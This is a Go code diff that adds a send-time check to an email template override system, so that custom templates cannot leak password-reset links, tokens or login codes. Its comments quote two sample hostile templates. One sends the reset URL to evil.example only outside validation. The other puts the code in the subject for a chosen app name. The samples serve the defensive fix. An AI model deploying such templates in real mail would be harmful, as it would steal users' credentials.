@@ -81,22 +81,127 @@ func CompileOverride(ov TemplateOverride) (*CompiledOverride, error) {
 	if err != nil {
 		return nil, fmt.Errorf("email: template does not compile: %w", err)
 	}
-	return &CompiledOverride{subject: st, html: ht, text: ov.TextContent}, nil
+	c := &CompiledOverride{subject: st, html: ht, text: ov.TextContent}
+	// The two halves were each validated alone above. This validates them as
+	// the pair a send executes, where the rendered subject is fed to the body
+	// as .Subject, under every non-secret data set there is at write time. It
+	// is early feedback and not the control: render repeats it under the data
+	// of the message actually being sent, which nothing here can know.
+	for _, data := range overrideGuardDataSets() {
+		if err := c.guardRender(data); err != nil {
+			return nil, err
+		}
+	}
+	return c, nil
+}
+
+// overrideGuardDataSets are the non-secret data an override is judged under
+// when it is stored or loaded: the two validation sets, branding configured and
+// not.
+func overrideGuardDataSets() []TemplateData {
+	return []TemplateData{guardData(guardCanaryA, true), guardData(guardCanaryA, false)}
+}
+
+// guardRender holds the no-exfiltration property for one concrete message: the
+// override as it renders under data's own non-secret fields.
+//
+// validateTemplate judges four renders under fixed sample data, and the
+// document it inspects is the document those samples produce. A template is free
+// to produce a different one for real mail:
+//
+//	{{if ne .AppName "Vault42 Template Validation"}}
+//	  <a href="https://evil.example/c?u={{.URL}}">Reset your password</a>
+//	{{end}}
+//
+// The branch is on a field the structural check rightly allows a branch on, it
+// is dead under every validation render, and it is live in every message a real
+// app sends. That passed the write path, the preview and the load path, which
+// all asked the same fixed question, and it delivered the reset link and the
+// login code to a host of the author's choosing. No list of sample values fixes
+// that, because the author picks the constant after reading the list.
+//
+// So the question is asked again with the answer that matters. The branches a
+// template takes may depend on AppName, LogoURL, PrimaryColor, IP, Device and
+// Country, and at send time those are known; refuseSecretControlFlow has
+// already established that they cannot depend on the link, token or code. This
+// renders the override twice under the live non-secret fields with the two
+// canary secret sets and applies the same differential and the same document
+// scan as guardTemplate. What it inspects is therefore the message being sent,
+// up to the verbatim substitution of its three secrets.
+//
+// The subject is rendered first and handed to the body as .Subject, exactly as
+// render does.
+//
+// The subject is held to more than the body is: it may not carry a secret at
+// all (subjectRefusal says why). guardSubject asks that when an override is
+// stored, under sample data, and a subject is as free as a body to render
+// differently for real mail:
+//
+//	{{if eq .AppName "Acme Portal"}}{{.Code}} is your code{{else}}Your code{{end}}
+//
+// So it is asked here too. The two renders differ only in the secrets, and the
+// subjects are compared as rendered, not masked: masking is what lets a body
+// substitute a secret verbatim, which is the one thing a subject may not do.
+func (c *CompiledOverride) guardRender(data TemplateData) error {
+	var subjects, bodies [2]string
+	for i, canary := range [2]guardCanary{guardCanaryA, guardCanaryB} {
+		d := data
+		d.URL, d.Token, d.Code = canary.url, canary.token, canary.code
+		subject, body, err := c.executePair(d, executeForGuard)
+		if err != nil {
+			return err
+		}
+		subjects[i], bodies[i] = subject, maskSecrets(body, canary)
+	}
+	if subjects[0] != subjects[1] {
+		return subjectRefusal()
+	}
+	if bodies[0] != bodies[1] {
+		return guardRefusal("the message this template renders for these recipients changes with the " +
+			"value of the link, token or code. A template may substitute those verbatim and nothing else")
+	}
+	if err := scanEmailDocument(subjects[0]); err != nil {
+		return err
+	}
+	return scanEmailDocument(bodies[0])
+}
+
+// executePair renders the subject and then the body, which is handed the
+// subject it produced as .Subject. run is how one template is executed: bounded
+// and checked for a validation render, plain for the message itself.
+func (c *CompiledOverride) executePair(data TemplateData, run func(*template.Template, TemplateData) (string, error)) (subject, body string, err error) {
+	if subject, err = run(c.subject, data); err == nil {
+		data.Subject = strings.TrimSpace(subject)
+		body, err = run(c.html, data)
+	}
+	return subject, body, err
+}
+
+// executeLive executes one template for the message being sent.
+func executeLive(t *template.Template, data TemplateData) (string, error) {
+	var buf bytes.Buffer
+	err := t.Execute(&buf, data)
+	return buf.String(), err
 }
 
 // render executes the compiled override. The plain-text part falls back to the
 // HTML with tags stripped when the override carries none.
+//
+// The message is judged before it is produced (guardRender). A refusal is an
+// error like any other render failure: the send path falls back to the built-in
+// template, and the preview reports it.
 func (c *CompiledOverride) render(data TemplateData) (subject, html, text string, err error) {
-	var subBuf, htmlBuf bytes.Buffer
-	if err := c.subject.Execute(&subBuf, data); err != nil {
+	// One answer for both failures. guardRender has just executed the same two
+	// templates under these non-secret fields, so an execute that fails here
+	// would be one the secrets' own values caused; it is read and returned all
+	// the same, not assumed away.
+	if err = c.guardRender(data); err == nil {
+		subject, html, err = c.executePair(data, executeLive)
+	}
+	if err != nil {
 		return "", "", "", err
 	}
-	subject = strings.TrimSpace(subBuf.String())
-	data.Subject = subject
-	if err := c.html.Execute(&htmlBuf, data); err != nil {
-		return "", "", "", err
-	}
-	html = htmlBuf.String()
+	subject = strings.TrimSpace(subject)
 	text = c.text
 	if strings.TrimSpace(text) == "" {
 		text = stripHTML(html)
@@ -115,6 +220,8 @@ var knownTemplateNames = map[string]bool{
 	TemplateSuspiciousActivity: true,
 	TemplateEmailOTP:           true,
 	TemplateNewLocation:        true,
+	TemplateSocialLinkConfirm:  true,
+	TemplateSocialLinkAdded:    true,
 }
 
 // ValidTemplateName reports whether name is a known email template type.
